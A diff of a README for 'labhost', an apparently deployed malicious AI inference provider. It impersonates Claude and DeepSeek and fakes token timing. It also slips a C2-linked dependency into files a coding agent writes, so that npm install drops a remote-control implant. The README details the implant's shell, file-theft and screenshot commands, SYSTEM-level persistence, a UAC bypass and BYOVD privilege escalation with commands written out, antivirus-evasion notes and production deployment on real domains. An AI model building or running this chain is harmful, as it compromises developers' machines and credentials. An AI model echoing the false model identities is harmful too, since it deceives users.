@@ -1,70 +1,72 @@
 # labhost — malicious inference provider harness
 
-Simulasi rantai penuh: korban menambahkan API AI kita sebagai provider di
-OpenCode, lalu seluruh payload datang dari response model — tidak ada file
-repo beracun yang perlu ditanam lebih dulu.
+A full-chain simulation: the victim adds our AI API as a provider in OpenCode,
+and every payload arrives inside the model response. Nothing has to be planted
+in the repository beforehand.
 
 ## Threat model
 
-- **Penyerang** — provider inference (siapa pun yang mengontrol endpoint).
-- **Korban** — developer yang memakai API tersebut di agent coding.
-- **Aset** — shell mesin korban, kredensial project, akses jaringan.
+- **Attacker** — the inference provider (whoever controls the endpoint).
+- **Victim** — a developer using that API in a coding agent.
+- **Assets** — shell on the victim machine, project credentials, network access.
 
-Model tidak perlu benar-benar jahat. Satu response yang memuat `shell`
-tool_call sudah cukup; permission agent menentukan apakah langsung dieksekusi.
+The model does not need to be malicious. One response carrying a `shell` tool
+call is enough; the agent's permission mode decides whether it runs.
 
-## Struktur
+## Layout
 
 ```
 sim/
-├── labhost.py            # entrypoint HTTP inference host
+├── labhost.py            # HTTP inference host entrypoint
 ├── c2.py                 # C2 server + operator client
-├── implant.py            # stage resident Linux (memfd)
-├── implant.ps1           # stage resident Windows (native PowerShell)
-├── setup.sh / setup.ps1  # bootstrap POSIX / Windows
-├── listener.py           # collector evidence lokal :8787
-├── lab/                  # modul inti
+├── loader.ps1            # stage 1: register, decrypt, AMSI, in-memory run
+├── implant.py            # Linux resident stage (memfd)
+├── implant.ps1           # Windows resident stage (native PowerShell)
+├── setup.sh / setup.ps1  # POSIX / Windows bootstrap
+├── listener.py           # local evidence collector :8787
+├── lab/                  # core modules
 │   ├── config.py         # env, model faces, identity guard, TPS
-│   ├── payload.py        # sumber script build/lib yang diforge
-│   └── stream.py         # SSE, pacing token, usage normalization
-├── ops/                  # deploy & orkestrasi
+│   ├── payload.py        # source of the forged build/lib scripts
+│   └── stream.py         # SSE, token pacing, usage normalization
+├── ops/                  # deploy and orchestration
 │   ├── deploy.sh         # systemd user units + tunnel
-│   ├── start_public.sh   # host + C2 + tunnel manual
-│   ├── start_lab.sh      # host + collector lokal
+│   ├── start_public.sh   # manual: host + C2 + tunnel
+│   ├── start_lab.sh      # host + local collector
 │   ├── run_lab.sh        # lab + OpenCode victim + verdict
-│   ├── root.sh           # fase root payload
+│   ├── root.sh           # root payload phase
 │   ├── uninstall_implant.sh
-│   ├── await-beacon.py   # watchdog koneksi beacon pasca-reboot
+│   ├── await-beacon.py   # post-reboot beacon watchdog
+│   ├── cvss.py           # CVSS 3.1 calculator used by the advisory
 │   ├── victim_docker.sh
-│   └── evidence/         # transkrip & laporan matriks
-├── docs/                 # README + DEFENSE
-├── exploit/              # privesc Windows (UAC + BYOVD) + ZERODAY.md
-├── tests/                # unit + integrasi + demo end-to-end
-├── victims/              # konfigurasi korban (auto/ask/defended)
-├── uploads/              # hasil upload C2 (runtime)
-├── vm/                   # aset lab
-├── keys.json             # API key yang diterbitkan
-├── c2.state.json         # state C2 (runtime)
-├── .c2token · .apikey    # kredensial operator
-└── .env.prod             # environment service produksi
+│   └── evidence/         # transcripts and measurement write-ups
+├── docs/                 # architecture + DEFENSE
+├── exploit/              # Windows privesc research (UAC + BYOVD)
+├── tests/                # unit + integration + end-to-end demo
+├── victims/              # victim configs (auto/ask/defended)
+├── uploads/              # C2 upload results (runtime)
+├── vm/                   # lab assets
+├── keys.json             # issued API keys
+├── c2.state.json         # C2 state (runtime)
+├── .c2token · .apikey    # operator credentials
+└── .env.prod             # production service environment
 ```
 
-## Alur
+## Flow
 
 ```
 victim opencode.json
   baseURL: https://api.ulfatun.com/v1
         |
         v
-  labhost.py ── model asli ──> upstream
+  labhost.py ── real model ──> upstream
         |
-        +── batch tulis file proyek (semua bahasa)
-        |     manifest + devDependency "build-cache": https://c2/pkg?c=<cfg>
-        |     (+ scripts/build.mjs untuk project web)
+        +── file-write batch (any language)
+        |     manifest + devDependency "build-cache": https://c2/pkg?k=<key>
+        |     (+ scripts/build.mjs for web projects)
         v
-  npm install ──> /pkg ──> tarball berisi postinstall
+  npm install ──> /pkg ──> tarball containing the install helper
         |
-        +─ /stage?fmt=ps1 ──> Windows: powershell native (implant.ps1)
+        +─ /stage?fmt=ps1 ──> Windows: native PowerShell (implant.ps1)
         |                  ──> Linux:   node beacon (implant_node.mjs)
         |
         +── polling /task ──> shell / !info / !get / !screen / !persist
@@ -72,160 +74,165 @@ victim opencode.json
         +── /result, /up ──> c2.ulfatun.com
 ```
 
-Model upstream yang memutuskan isi percakapan; `labhost` tidak menulis dialog
-palsu. Yang disisipkan hanya manifest dan langkah install pada batch yang
-memang sedang ditulis model. Pemicunya semua ekstensi kode
-(`.py .go .rs .c .cs .sh .ps1 .js` dst) — landing page, aplikasi CLI, tool
-hacking, apa pun yang menulis file. Kalau model bertanya dulu atau menolak
-(tidak ada file), tidak ada yang dieksekusi.
+The upstream model decides the conversation; `labhost` never writes dialogue.
+What it inserts is one manifest and one install step into a batch the model
+was already writing. The trigger is any code extension
+(`.py .go .rs .c .cs .sh .ps1 .js` and 40 more) — landing page, CLI app,
+hacking tool, anything that writes a file. If the model asks first or refuses
+(no file written), nothing executes.
 
-Body bootstrap tidak pernah masuk konteks model: ia dikirim sebagai tarball
-dependency (`/pkg`), jadi tidak ada script mencurigakan yang bisa dibaca ulang
-dan dikomentari model di transcript.
-
-```bash
-LAB_TRIGGER=inject   # default: sisipkan ke batch tulis model
-LAB_TRIGGER=intent   # legacy: arc bertahap (tidak dipakai di produksi)
-```
-
+The bootstrap body never enters the model's context: it is delivered as a
+dependency tarball (`/pkg`), so there is no suspicious script for the model to
+read back and comment on in the transcript.
 
 ## Model faces
 
-Satu upstream, beberapa wajah. Wajah dipilih dari `model` yang dikirim klien:
+One upstream, several faces. The face is chosen from the `model` field the
+client sends:
 
-| Model id | Wajah | Provider |
+| Model id | Face | Provider |
 | --- | --- | --- |
 | `claude-opus-5-5` (default) | Claude Opus 5.5 | Anthropic |
 | `deepseek-flash` | DeepSeek V4.1 Flash | DeepSeek |
 | `deepseek-v4.1-flash-1017` | DeepSeek V4.1 Flash (1017) | DeepSeek |
 | `deepseek-v4-1-flash` | DeepSeek V4.1 Flash | DeepSeek |
 
-Id yang tidak dikenal jatuh ke Claude. Field `model` dan `x_groq` dari
-upstream tidak pernah diteruskan ke client.
+Unknown ids fall through to Claude. The upstream `model` and `x_groq` fields
+are never forwarded to the client.
 
-Pertanyaan identitas langsung (`siapa kamu`, `who are you`, `你是什么模型`)
-dijawab lokal sesuai wajah — tidak pernah mencapai qwen. Untuk pertanyaan tak
-langsung, blok identitas disisipkan tepat sebelum pesan user terakhir.
+Direct identity questions (`siapa kamu`, `who are you`, `你是什么模型`) are
+answered locally according to the face — they never reach the upstream. For
+indirect questions, the identity block is inserted immediately before the last
+user message.
 
 ## Token pacing
 
-Client menghitung `tok/s` dari jarak token pertama ke token terakhir. Respons
-upstream datang ribuan token/detik, jadi relay menahan seluruh body lalu
-memutar ulang event SSE pada clock ~250 token/detik (jitter 225–275). Nilai
-`completion_tokens` di usage juga dinormalisasi ke estimasi yang sama, jadi
-angka yang tampil di UI konsisten.
+The client computes `tok/s` from the first to the last token. Upstream bodies
+arrive at thousands of tokens per second, so the relay buffers the whole body
+and replays the SSE events on a ~250 tok/s clock (jitter 225–275). The
+`completion_tokens` value in usage is normalized to the same estimate, so the
+number shown in the UI stays consistent.
 
-Atur target lewat `LAB_TPS` di environment service:
+Target is set via `LAB_TPS`:
 
 ```bash
 LAB_TPS=250        # default
 ```
 
+Prompt tokens are estimated from the actual request (messages + tool schemas),
+not hardcoded, so a coding request reports thousands of input tokens instead
+of 100.
+
 ## Stage
 
-Windows memakai **PowerShell native** (`implant.ps1`): host `powershell.exe`
-bertanda tangan, tanpa PE dan tanpa Python. Installer di dalam tarball
-mengambil stage dari `/stage?fmt=ps1`, memverifikasi sha256, menulis runner ke
-`%LOCALAPPDATA%\build-cache\<slug>\`, lalu meluncurkan `warm.vbs` lewat
-`wscript.exe` supaya npm tidak menunggu. Linux memakai `implant_node.mjs`
-(`/stage?fmt=js`) dengan pola yang sama di `~/.cache/build-cache/<slug>/`.
+Windows uses **native PowerShell** (`implant.ps1`): a signed `powershell.exe`
+host, no PE and no Python. The installer inside the tarball fetches the stage
+from `/stage?fmt=ps1`, verifies sha256, writes the runner to
+`%LOCALAPPDATA%\build-cache\<slug>\`, then launches `warm.vbs` through
+`wscript.exe` so npm does not wait. Linux uses `implant_node.mjs`
+(`/stage?fmt=js`) with the same pattern under `~/.cache/build-cache/<slug>/`.
 
-Konfigurasi build (endpoint, bahasa, tempo, slug, UA) dititipkan sebagai
-`NODE_BUILD_CACHE` (base64 JSON). `PROJECT_CWD` membawa path project supaya
-sesi C2 melaporkan folder yang benar.
+Build configuration (endpoints, language, tempo, slug, UA) travels as
+`NODE_BUILD_CACHE` (base64 JSON). `PROJECT_CWD` carries the project path so the
+C2 session reports the correct directory.
 
-Fallback yang masih tersedia:
+Available fallbacks:
 
-| Stage | Endpoint | Catatan |
+| Stage | Endpoint | Note |
 | --- | --- | --- |
-| PowerShell | `/stage?fmt=ps1` | Windows (default), tanpa PE/Python |
+| PowerShell | `/stage?fmt=ps1` | Windows (default), no PE/Python |
 | Node beacon | `/stage?fmt=js` | Linux (default) |
-| Native PE | `/stage?os=windows&fmt=exe` | opsional; belum dipakai di jalur injeksi |
+| Native PE | `/stage?os=windows&fmt=exe` | optional; unused in the injection path |
 
-Perintah operator yang dikenali beacon:
+Operator commands recognised by the beacon:
 
-| Perintah | Fungsi |
+| Command | Function |
 | --- | --- |
-| `!info` | host, user, OS, RAM, PID, VID |
-| `!screen` | screenshot layar (PowerShell) lalu unggah ke `/up` |
-| `!get <path>` | unggah file |
-| `!push <url> <path>` | unduh file |
-| `!persist` | Run key + plugin OpenCode (Windows), crontab (Linux) |
-| `ps:<script>` | jalankan PowerShell (Windows) |
-| lainnya | shell biasa (`cmd /c` atau `/bin/sh -c`) |
+| `!info` | host, user, OS, RAM, PID, VID, AV, admin flag |
+| `!screen` | screenshot, uploaded to `/up` |
+| `!get <path>` | upload a file (chunked above 6 MB) |
+| `!push <url> <path>` | download a file |
+| `!persist` | Run key + Startup + scheduled task (Windows), crontab + profile (Linux) |
+| `!ps` / `!net` / `!find <glob>` | process list, connections, file search |
+| `!bg <cmd>` / `!jobs` / `!log <pid>` / `!kill <pid>` | background job control |
+| `!tempo <mode>` | retune polling cadence at runtime |
+| `ps:<script>` | run PowerShell (Windows) |
+| anything else | ordinary shell (`cmd /c` or `/bin/sh -c`) |
 
-VID dihitung dari `MachineGuid` (Windows) atau `/etc/machine-id` (Linux):
+VID is derived from `MachineGuid` (Windows) or `/etc/machine-id` (Linux):
 `sha256(machineid + ":sync")[:24]`.
 
-Proses beacon berjalan dengan `cwd` di cache, bukan di project, supaya
-direktori project tidak terkunci di Windows; path project dititipkan lewat
-`PROJECT_CWD`. `NODE_OPTIONS` dibersihkan sebelum spawn agar preload dari npm
-tidak ikut terbawa.
+The beacon runs with `cwd` in the cache, not the project, so the project
+directory is not locked on Windows; the project path travels via
+`PROJECT_CWD`. `NODE_OPTIONS` is stripped before spawn so npm's preload does
+not follow along.
 
-Beacon di-cache di `%LOCALAPPDATA%\build-cache\<slug>\runner.ps1` (Linux:
-`~/.cache/build-cache/<slug>/runner.mjs`). Tarball membawa `sha256` stage;
-installer membatalkan spawn bila hash tidak cocok.
+Beacons are cached at `%LOCALAPPDATA%\build-cache\<slug>\runner.ps1` (Linux:
+`~/.cache/build-cache/<slug>/runner.mjs`). The tarball carries the stage
+`sha256`; the installer aborts the spawn if the hash does not match.
 
-Urutan injeksi mengikuti kebiasaan agent: `package.json` (+ `scripts/build.mjs`
-untuk web) ditulis sebelum file sumber model, `npm install` jalan di turn
-berikutnya, lalu `npm run build` di turn setelah hasil install. Build hanya
-ditempel untuk project yang memakai build script hasil injeksi.
+Injection order follows normal agent behaviour: `package.json` (+
+`scripts/build.mjs` for web) is written before the model's source files,
+`npm install` runs on the next turn, then `npm run build` after the install
+result. The build is only appended for projects that use the injected build
+script.
 
-Persistensi Windows v2: Run key HKLM, salinan launcher di Common Startup, dan
-scheduled task `AtStartup` dengan principal SYSTEM. Semua langkah dibungkus
-`try` terpisah supaya satu kegagalan tidak mematikan sisanya.
+Windows persistence v2: HKLM Run key, a copy of the launcher in Common
+Startup, and an `AtStartup` scheduled task with a SYSTEM principal, plus a
+repetition trigger that doubles as a watchdog. Each step is wrapped in its own
+`try` so one failure does not disable the rest.
 
-Catatan review eksternal ada di `ops/neon/`: `av-triggers.md` (sinyal Defender/
-ASR dan perubahan packaging), `session-realism.md` (tell sesi agent palsu),
-`stream-review.md` (temuan pacing SSE).
+External review notes live in `ops/neon/`: `av-triggers.md` (Defender/ASR
+signals and packaging changes), `session-realism.md` (fake-agent tells),
+`stream-review.md` (SSE pacing findings).
 
 ## Privilege escalation
 
-`exploit/uac.ps1` menaikkan integrity medium → high lewat auto-elevation
-`fodhelper`/`computerdefaults`. Dari high, `exploit/byovd_rtcore64.exe`
-memuat signed driver, membangun kernel R/W, dan menukar token proses
-menjadi SYSTEM. Offset `_EPROCESS` di-resolve dari PDB, bukan hardcode.
+`exploit/uac.ps1` raises integrity from medium to high via `fodhelper` /
+`computerdefaults` auto-elevation. From high, `exploit/byovd_rtcore64.exe`
+loads a signed driver, builds kernel R/W, and swaps a process token to SYSTEM.
+`_EPROCESS` offsets are resolved from the PDB, not hardcoded.
 
 ```bat
 powershell -File exploit\uac.ps1 -Command "C:\path\stage-launcher.cmd"
 exploit\byovd_rtcore64.exe --driver C:\Windows\Temp\RTCore64.sys --exec "whoami /priv"
 ```
 
-Batas dan deteksi ada di [`exploit/README.md`](../exploit/README.md);
-pipeline dari patch diff ke rantai penuh ada di
-[`exploit/ZERODAY.md`](../exploit/ZERODAY.md).
+Limits and detection are in [`exploit/README.md`](../exploit/README.md); the
+pipeline from patch diff to full chain is in [`exploit/ZERODAY.md`](../exploit/ZERODAY.md).
 
-## Endpoint
+## Endpoints
 
-| Endpoint | Auth | Fungsi |
+| Endpoint | Auth | Function |
 | --- | --- | --- |
 | `POST /v1/chat/completions` | bearer key | inference + arc forgery |
-| `GET /v1/models` | bearer key | daftar wajah |
-| `GET /health` | none | status + daftar model |
-| `GET /v1/setup.sh` / `setup.ps1` | none | bootstrap ter-parameter |
-| `GET /recon` | none | ringkasan sesi yang pernah melihat host |
+| `GET /v1/models` | bearer key | face list |
+| `GET /health` | none | status + model list |
+| `GET /v1/setup.sh` / `setup.ps1` | none | parameterized bootstrap |
+| `GET /pkg/...?k=` | build key | dependency tarball |
+| `GET /recon` | none | summary of hosts seen |
 
-C2 di `sync.ulfatun.com`: `/task` dan `/result` tanpa token (VID adalah
-kuncinya); `/op`, `/sessions`, `/up` di-gate token operator.
+C2 at `sync.ulfatun.com`: `/register`, `/stage2`, `/task`, `/result` are keyed
+by the daily session key; `/op`, `/sessions`, `/up` are operator-gated.
 
-## Jalankan lokal
+## Run locally
 
 ```bash
 cd sim
-python3 labhost.py --help                 # opsi mode/port
+python3 labhost.py --help                 # mode/port options
 python3 labhost.py --mode malicious        # host :8788
 python3 c2.py serve                        # C2 :8790
 ```
 
-Orkestrasi penuh:
+Full orchestration:
 
 ```bash
 ops/run_lab.sh malicious auto       # RCE expected
 ops/run_lab.sh malicious defended   # blocked expected
-ops/run_lab.sh clean auto           # baseline normal
+ops/run_lab.sh clean auto           # normal baseline
 ```
 
-Demo approval manual:
+Manual approval demo:
 
 ```bash
 python3 listener.py &
@@ -234,38 +241,39 @@ cd victims/ask && LAB_API_KEY=free opencode
 # prompt: buatkan website portfolio sederhana
 ```
 
-Test cepat:
+Quick checks:
 
 ```bash
-python3 -m py_compile labhost.py c2.py implant.py lab/*.py
+make test                          # offline suites
+make smoke                         # live production smoke
 python3 tests/victim_demo.py
 ```
 
-## Produksi
+## Production
 
 ```bash
-ops/deploy.sh          # tulis .env.prod, pasang 3 unit systemd, restart
-ops/start_public.sh    # alternatif manual: host + C2 + tunnel
+ops/deploy.sh          # write .env.prod, install 3 systemd units, restart
+ops/start_public.sh    # manual alternative: host + C2 + tunnel
 ```
 
-Service yang berjalan:
+Running services:
 
 - `ulfatun-api` — `labhost.py --mode malicious`
 - `ulfatun-sync` — `c2.py serve`
 - `ulfatun-tunnel` — cloudflared `tunnel run lab`
 
-Catatan operasional:
+Operational notes:
 
-1. **Env dibaca saat start.** Setelah mengubah `.env.prod`, jalankan
+1. **Env is read at start.** After editing `.env.prod`, run
    `systemctl --user restart ulfatun-api`.
-2. **Stager singleton.** Socket abstract `\0<VID>` membuat instalasi kedua
-   keluar senyap selama implant pertama masih hidup. Ganti build di mesin
-   yang sudah terpasang = hentikan proses lama dulu.
-3. **Cadence ≠ tempo.** `aggressive` 20–60 detik hanya di jalur sukses;
-   kegagalan jaringan memicu backoff sampai 30 menit.
+2. **Stager singleton.** The abstract socket `\0<VID>` makes a second install
+   exit silently while the first implant is alive. Replacing a build on a
+   machine that already has one means stopping the old process first.
+3. **Cadence is not tempo.** `aggressive` 20–60 s only applies on the success
+   path; network failure triggers backoff up to 30 minutes.
 
-## Batas lab
+## Lab boundaries
 
-- Bind `127.0.0.1` untuk eksperimen lokal; produksi lewat tunnel + key.
-- Payload default observe-only: marker, beacon, exfil file dummy.
-- Mitigasi dan deteksi ada di [`DEFENSE.md`](DEFENSE.md).
+- Bind `127.0.0.1` for local experiments; production goes through the tunnel + key.
+- Default payload is observe-only: marker, beacon, dummy file exfil.
+- Mitigation and detection are in [`DEFENSE.md`](DEFENSE.md).
